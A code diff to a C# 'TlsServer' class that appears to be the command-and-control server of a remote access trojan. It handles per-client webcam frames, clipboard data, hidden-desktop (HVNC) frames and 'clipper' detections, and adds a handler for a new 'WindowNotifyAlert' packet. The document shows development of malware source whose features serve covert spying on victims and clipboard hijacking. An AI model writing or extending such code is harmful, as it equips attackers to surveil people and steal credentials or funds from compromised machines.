@@ -35,7 +35,8 @@ public class TlsServer
     public event Action<string, string>? WcamFrameReceived;     // clientId, rawJson
     public event Action<string, string>? RdpClipboardReceived;  // clientId, text
     public event Action<string, string>? HvncFrameReceived;     // clientId, rawJson
-    public event Action<string, ClipperDetectedData>? ClipperDetectedReceived; // clientId, data
+    public event Action<string, ClipperDetectedData>?     ClipperDetectedReceived;    // clientId, data
+    public event Action<string, WindowNotifyAlertData>?   WindowNotifyAlertReceived;  // clientId, data
     public event Action<string>? OnLog;
 
     public bool IsRunning { get; private set; }
@@ -505,6 +506,12 @@ public class TlsServer
                         var clipDet = JsonConvert.DeserializeObject<ClipperDetectedData>(packet.Data);
                         if (clipDet != null)
                             ClipperDetectedReceived?.Invoke(client.Id, clipDet);
+                        break;
+
+                    case PacketType.WindowNotifyAlert:
+                        var wnAlert = JsonConvert.DeserializeObject<WindowNotifyAlertData>(packet.Data);
+                        if (wnAlert != null)
+                            WindowNotifyAlertReceived?.Invoke(client.Id, wnAlert);
                         break;
 
                     default:
